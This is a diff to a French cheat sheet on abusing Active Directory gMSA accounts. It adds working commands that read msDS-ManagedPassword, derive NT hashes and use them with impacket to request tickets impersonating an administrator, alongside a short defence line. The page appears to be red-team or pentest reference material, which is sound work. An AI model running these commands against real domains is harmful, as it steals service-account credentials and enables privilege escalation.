@@ -36,5 +36,7 @@ sections:
       - "**Parade** : restreindre qui peut lire, auditer les droits sur les gMSA, mots de passe rotés automatiquement (par défaut)."
   - titre: Outils
     points:
-      - "`gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab`"
-      - "PowerView `Get-DomainGMSA`"
+
+      - "`gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab` — lit `msDS-ManagedPassword` des gMSA lisibles et calcule leur hash NT ; `nxc ldap 10.0.0.10 -u utilisateur -p motdepasse --gmsa` en équivalent."
+      - "Côté Windows : `Get-ADServiceAccount -Identity svc-web -Properties msDS-ManagedPassword | Select-Object -ExpandProperty msDS-ManagedPassword | Set-Content -Encoding Byte svc-web.bin` (module ActiveDirectory ; PowerView n'a pas de fonction gMSA), puis conversion du blob en hash NT avec le KDF de gMSADumper."
+      - "Utiliser le hash : `impacket-getST -spn cifs/srv01.domaine.lab -impersonate administrateur -dc-ip 10.0.0.10 domaine.lab/svc-web$ -hashes :<hash>` si la gMSA est en délégation, ou `impacket-getTGT domaine.lab/svc-web$ -hashes :<hash>` pour un TGT."
